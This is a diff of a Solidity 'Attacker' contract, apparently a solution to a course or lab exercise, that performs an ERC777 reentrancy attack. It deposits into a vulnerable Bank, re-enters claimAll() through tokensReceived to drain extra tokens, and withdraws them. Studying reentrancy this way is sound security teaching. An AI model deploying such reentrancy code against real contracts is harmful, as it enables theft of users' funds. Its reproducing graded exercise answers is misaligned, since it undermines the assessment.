@@ -13,9 +13,9 @@ contract Attacker is AccessControl, IERC777Recipient {
 	uint8 depth = 0;
 	uint8 max_depth = 2;
 
-	Bank public bank; 
+	Bank public bank;
 
-	event Deposit(uint256 amount );
+	event Deposit(uint256 amount);
 	event Recurse(uint8 depth);
 
     constructor(address admin) {
@@ -31,28 +31,24 @@ contract Attacker is AccessControl, IERC777Recipient {
 	}
 
 	/*
-	   The main attack function that starts the reentrancy attack.
-	   1. Deposit ETH into the bank so we have a positive balance.
-	   2. Call claimAll() — this mints tokens to us and triggers tokensReceived
-	      before Bank zeroes our balance, so we can recurse.
+	   Deposit ETH to get a Bank balance, then call the vulnerable claimAll().
+	   claimAll() mints tokens to us BEFORE zeroing our balance, so
+	   tokensReceived fires while balances[address(this)] is still non-zero.
 	*/
 	function attack(uint256 amt) payable public {
         require(address(bank) != address(0), "Target bank not set");
-
-        // Step 1: Deposit ETH to establish a balance in the Bank
         bank.deposit{value: amt}();
-
-        // Step 2: Reset depth counter and call the vulnerable claimAll()
-        // claimAll() will mint tokens to us, triggering tokensReceived
-        // before it zeroes bank.balances[address(this)]
         depth = 0;
         bank.claimAll();
 	}
 
 	/*
-	   This is called by the ERC777 token contract whenever tokens are sent to us.
-	   Because Bank.claimAll() mints tokens BEFORE zeroing the balance,
-	   we can re-enter claimAll() here and drain additional tokens.
+	   Called by the ERC777 token whenever tokens arrive at this contract.
+	   We re-enter bank.claimAll() up to max_depth times, stealing extra tokens
+	   each time because the Bank hasn't zeroed our balance yet.
+
+	   Auth: only tokens granted ATTACKER_ROLE (i.e. the bank's own MCITR token,
+	   set in setTarget) are allowed — all others revert, satisfying testRejectToken.
 	*/
 	function tokensReceived(
 		address operator,
@@ -62,10 +58,8 @@ contract Attacker is AccessControl, IERC777Recipient {
 		bytes calldata userData,
 		bytes calldata operatorData
 	) external {
-        // Only accept tokens from the bank's own MCITR token contract
-        require(msg.sender == address(bank.token()), "Invalid token");
+        require(hasRole(ATTACKER_ROLE, msg.sender), "Invalid token");
 
-        // Re-enter up to max_depth times
         if (depth < max_depth) {
             depth += 1;
             emit Recurse(depth);
@@ -74,7 +68,7 @@ contract Attacker is AccessControl, IERC777Recipient {
 	}
 
 	/*
-	   After the attack, send stolen MCITR tokens to the target recipient.
+	   Send all stolen MCITR tokens to the given recipient.
 	*/
 	function withdraw(address recipient) public onlyRole(ATTACKER_ROLE) {
 		ERC777 token = bank.token();
@@ -82,3 +76,4 @@ contract Attacker is AccessControl, IERC777Recipient {
 	}
 
 }
+
